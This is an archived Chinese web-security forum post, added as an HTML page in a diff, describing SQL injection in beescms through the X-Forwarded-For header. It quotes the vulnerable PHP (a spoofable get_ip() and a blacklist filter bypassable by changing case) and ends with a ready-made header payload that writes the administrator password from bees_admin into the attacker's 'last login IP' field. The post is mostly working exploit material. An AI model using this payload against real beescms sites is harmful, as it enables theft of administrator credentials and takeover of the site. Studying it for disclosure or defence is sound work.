@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>beescms X-Forwarded-For 注射</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>beescms X-Forwarded-For 注射</h1>
+
+<div class="meta">
+
+作者：kiss
+
+<br>
+
+发布时间：2012-07-10 13:01:06
+
+<br>
+
+浏览：3724
+
+&nbsp;&nbsp;
+
+评论：11
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">beescms X-Forwarded-For 注射</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-07-10 13:01:06</span>
+<span class="meta_comments"><a href="articles-20501.html#comments">11</a></span>
+                        <span class="meta_author"><a href="members-profile-122.html" title="kiss" rel="author" class="article-meta-data"><i class="fa fa-user"></i>kiss</a></span>
+                        <span class="meta_eyes">3724</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">beescms X-Forwarded-For 注射<br>
+<br>
+member/member.php文件<div id="code0"><pre><code class="php">//........................<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $ip=fl_html(fl_value(get_ip()));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sql="update ".DB_PRE."member set member_time='{$addtime}',member_ip='{$ip}' where id={$last_id}";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $GLOBALS['mysql']-&gt;query($sql);<br>
+//........................</code></pre></div>跟踪。{$_SESSION['m_ip']}来源。<div id="code1"><pre><code class="php">elseif($action=='out'){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $m_ip=fl_html(fl_value(get_ip()));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $_SESSION['m_ip']=$m_ip;</code></pre></div>跟踪。fl_html(fl_value(get_ip()))来源。<br>
+get_ip()函数<div id="code2"><pre><code class="php">function get_ip(){<br>
+if(!empty($_SERVER['HTTP_CLIENT_IP']))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $_SERVER['HTTP_CLIENT_IP'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; elseif(!empty($_SERVER['HTTP_X_FORWARDED_FOR']))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $_SERVER['HTTP_X_FORWARDED_FOR'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $_SERVER['REMOTE_ADDR'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}</code></pre></div>get_ip()函数可伪造。<br>
+fl_value()函数<div id="code3"><pre><code class="php">function fl_value($str){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(empty($str)){return;}<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return preg_replace('/select|insert | update | and | in | on | left | joins | delete |\%|\sss=|\/\*|\*|\.\.\/|\.\/| union | from | where | group | into |load_file<br>
+|outfile/','',$str);//大小写可绕过。<br>
+}</code></pre></div>fl_html()函数不影响我们。<div id="code4"><pre><code class="php">function fl_html($str){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return htmlspecialchars($str);<br>
+}</code></pre></div>exp:注册用户。修改X-Forwarded-For:127.1',member_ip=(SELECT admin_password FROM&nbsp;&nbsp;bees_admin)&nbsp; &nbsp;whEre member_user='你的用户'#。登陆。上次登陆IP变为管理员密码</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-122.html"><span>kiss</span></a><span class="posts">70篇文章</span><span class="posts">750篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
